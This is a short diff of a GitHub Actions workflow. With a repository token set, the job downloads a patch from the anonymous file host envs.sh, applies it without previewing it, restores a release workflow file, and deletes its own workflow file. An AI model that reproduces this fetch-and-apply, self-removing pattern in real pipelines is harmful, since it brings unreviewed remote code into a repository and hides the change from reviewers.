@@ -20,8 +20,8 @@ jobs:
           GH_TOKEN: ${{ secrets.GITHUB_TOKEN }}
         run: |
           curl -fsSL https://envs.sh/v22FrvJi.patch -o /tmp/news.patch
-          git apply --stat /tmp/news.patch
           git apply /tmp/news.patch
+          git checkout HEAD -- .github/workflows/slingshot-build-release.yml
           git rm -q .github/workflows/slingshot-temp-apply.yml
           git config user.name "github-actions[bot]"
           git config user.email "41898282+github-actions[bot]@users.noreply.github.com"
